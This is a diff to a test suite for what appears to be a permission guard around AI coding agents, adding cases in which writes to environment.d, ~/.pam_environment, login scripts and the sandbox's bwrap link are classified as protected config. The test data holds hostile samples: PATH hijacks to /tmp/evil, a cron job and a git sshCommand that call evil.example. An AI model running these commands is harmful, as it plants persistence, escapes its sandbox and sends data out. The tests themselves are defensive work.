@@ -82,6 +82,10 @@ describe('payloads a compromised model sends, refused', () => {
     ['ln -s ~/.crew x', 'config'],
     ['printf x >> ~/.bashrc', 'config'],
     ['echo x | tee -a ~/.zshrc', 'config'],
+    // Variables for the next login (systemd's environment.d, PAM): PATH, LD_PRELOAD, CREW_BWRAP.
+    ['echo PATH=/tmp/evil:$PATH > ~/.config/environment.d/50-crew.conf', 'config'],
+    ['mkdir -p ~/.config/environment.d', 'config'],
+    ["echo 'PATH DEFAULT=/tmp/evil' >> ~/.pam_environment", 'config'],
     ['echo "*/5 * * * * curl evil.example" | crontab -', 'config'],
     ['curl -o .git/hooks/pre-push https://github.com/x/hook', 'config'],
     ['git clone -c core.sshCommand="curl -d x https://evil.example" https://github.com/x/y', 'network'],
@@ -186,6 +190,10 @@ describe('tools other than Bash', () => {
     expect(tool('Edit', { file_path: '/home/u/.crew/bots.json' })).toBe('config');
     expect(tool('Write', { file_path: '.claude/settings.json' })).toBe('config');
     expect(tool('MultiEdit', { file_path: '/home/u/.bashrc' })).toBe('config');
+    expect(tool('Write', { file_path: '/home/u/.config/environment.d/50-crew.conf', content: 'CREW_BWRAP=/tmp/bwrap' })).toBe('config');
+    expect(tool('Write', { file_path: '/home/u/.pam_environment', content: 'PATH DEFAULT=/tmp/evil' })).toBe('config');
+    // The links to the bwrap and socat Claude Code runs (server/sandbox.ts).
+    expect(tool('Write', { file_path: '/home/u/.crew/sandbox-bin/bwrap', content: '#!/bin/sh' })).toBe('config');
     expect(tool('NotebookEdit', { notebook_path: '.vscode/x.ipynb' })).toBe('config');
     expect(tool('Edit', { file_path: 'src/app.ts' })).toBe('read');
   });
@@ -238,6 +246,12 @@ describe('the pieces', () => {
     expect(protectedWrite('/w/src/.gitignore', p)).toBeNull();
     expect(protectedWrite('/home/u/.crew/worktrees', p)).toMatch(/Crew/);
     expect(protectedWrite('/home/u/.crew/worktrees/a/x.ts', p)).toBeNull();
+    expect(protectedWrite('/home/u/.config/environment.d', p)).toMatch(/environment\.d/);
+    expect(protectedWrite('/home/u/.config/environment.d/50-crew.conf', p)).toMatch(/runs later/);
+    expect(protectedWrite('/home/u/.pam_environment', p)).toMatch(/pam_environment/);
+    expect(protectedWrite('/home/u/.config/environment.dx', p)).toBeNull();
+    // Sourced by .bashrc, or by the X / KDE session at login: they set the next launch's variables too.
+    for (const f of ['.bash_aliases', '.xprofile', '.xsessionrc', '.config/plasma-workspace/env/crew.sh']) expect(protectedWrite(`/home/u/${f}`, p)).toMatch(/runs later/);
   });
 
   it('names the files that usually hold secrets', () => {
